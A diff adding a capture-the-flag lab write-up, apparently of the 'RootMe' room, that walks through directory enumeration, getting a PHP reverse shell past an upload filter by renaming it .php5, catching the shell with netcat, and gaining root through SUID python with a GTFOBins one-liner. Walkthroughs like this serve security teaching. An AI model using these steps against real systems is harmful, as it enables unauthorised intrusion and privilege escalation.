@@ -53,7 +53,60 @@ gobuster dir -u http://10.10.9.84/ -w /usr/share/wordlists/dirbuster/directory-l
 /panel                (Status: 301) [Size: 308] [--> http://10.10.9.84/panel/]  
 
 Navigating to the /panel endpoint we see an upload page.
+
 ![image](https://user-images.githubusercontent.com/95198819/186203290-b17b65ed-a5af-4515-9cbb-1b0362a08e42.png)
+
+We will try and upload a shell from revshells.com for .php
+
+![image](https://user-images.githubusercontent.com/95198819/186203634-3dd8e2b5-8db7-4480-a3af-57e3b2717c46.png)
+
+
+Alright so PHP is not permitted, but I wonder what the filtering here looks like. I will be trying to do an upload of exploit.php5
+
+![image](https://user-images.githubusercontent.com/95198819/186203858-834e1aca-0eaa-44f7-be59-aff392d18f11.png)
+
+Bingo!
+
+We will now navigate to /uploads endpoint and we see our file presented there.
+Before we click, lets start a listener on our attacking machine
+
+└─# nc -lnvp 9001                                  
+listening on [any] 9001 ...
+connect to [10.9.2.110] from (UNKNOWN) [10.10.9.84] 55664
+Linux rootme 4.15.0-112-generic #113-Ubuntu SMP Thu Jul 9 23:41:39 UTC 2020 x86_64 x86_64 x86_64 GNU/Linux
+ 15:52:10 up 14 min,  0 users,  load average: 0.21, 0.57, 0.49
+USER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+sh: 0: can't access tty; job control turned off
+$ 
+
+Nice lets stabilize the shell and check who we are
+bash-4.4$ whoami
+www-data
+
+When we read /etc/passwd we see that we have another user rootme
+
+When we run the following command:
+find / -type f -perm -4000 2>/dev/null
+we find an interesting binary with a SUID set /usr/bin/python
+
+Referencing GTFO bins we can find a route for privilege escalation:
+
+./python -c 'import os; os.execl("/bin/sh", "sh", "-p")'
+
+Running the command we see:
+bash-4.4$ python -c 'import os;os.execl("/bin/sh", "sh", "-p")'
+# whoami
+root
+# 
+
+We have acheived root!
+
+
+
+
+
+
 
 
 
